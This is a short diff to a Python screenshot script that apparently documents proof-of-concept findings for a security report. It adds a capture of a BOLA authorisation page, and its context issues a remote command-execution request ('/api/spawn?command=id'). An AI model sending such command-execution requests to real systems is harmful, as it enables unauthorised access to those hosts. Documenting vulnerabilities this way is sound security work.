@@ -96,6 +96,10 @@ def main():
         page.wait_for_timeout(800)
         save(page, "01-overview.png")
 
+        page.goto((HERE / "poc-authz.html").as_uri())
+        page.wait_for_timeout(500)
+        save(page, "07-bola.png")
+
         get_page(page, "Direct command execution — /api/spawn",
                  f"{args.base}/api/spawn?command=id")
         save(page, "02-command-execution.png", full=False)
